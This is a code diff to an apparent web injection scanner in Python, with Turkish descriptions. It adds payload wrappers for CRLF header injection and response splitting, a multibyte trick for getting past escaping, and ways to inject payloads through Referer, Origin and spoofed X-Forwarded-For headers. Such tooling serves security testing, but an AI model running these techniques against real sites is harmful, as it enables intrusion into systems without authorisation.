@@ -119,7 +119,24 @@ def wrap(spec, payload):
         lead = spec.get("lead") or MB_LEAD
         q = quote(payload, safe="")
         return q.replace("%22", lead + "%22").replace("%27", lead + "%27"), True
+    if k == "crlf":
+        sep = spec.get("sep") or "%0d%0a"
+        head = quote(spec.get("pre") or "", safe="")
+        return (head + sep + "Content-Type:%20text/html" + sep + "Content-Length:%20"
+                + str(len(payload.encode("utf-8", "replace"))) + sep + sep
+                + quote(payload, safe="")), True
     return payload, False
+
+
+def field(spec, payload):
+    if not spec:
+        return payload
+    value, raw = wrap(spec, payload)
+    return payload if raw else value
+
+
+def form_specs(specs):
+    return [s for s in specs if s.get("k") in ("b64", "struct", "url", "wide", "pad", "keep")]
 
 
 def target(url, name, payload, spec=None, hpp=None):
@@ -153,4 +170,24 @@ def label(spec):
     if k == "mb":
         return ("tirnaktan once %s bayti gonderilir; cok baytli karakter kumesi kacis "
                 "icin eklenen ters boluyu yutuyor" % (spec.get("lead") or MB_LEAD))
+    if k == "crlf":
+        return ("deger yanit basligina giriyor; %s ile baslik bitirilir, Content-Type "
+                "text/html yapilir ve govdeye yuk yazilir" % (spec.get("sep") or "%0d%0a"))
     return ""
+
+
+REFERER_PARAMS = ("q", "s", "search", "query", "keyword", "term", "ref", "utm_source",
+                  "utm_term", "utm_campaign", "utm_content")
+REFERER_BASE = "https://xpars.example/"
+
+
+def header_value(hname, payload, wrap_kind=None):
+    low = (hname or "").lower()
+    if wrap_kind == "refq":
+        v = quote(payload, safe="")
+        return REFERER_BASE + "?" + "&".join("%s=%s" % (k, v) for k in REFERER_PARAMS)
+    if low in ("referer", "origin", "x-forwarded-host"):
+        return REFERER_BASE + payload
+    if "ip" in low or "forwarded-for" in low:
+        return "127.0.0.1, " + payload
+    return payload
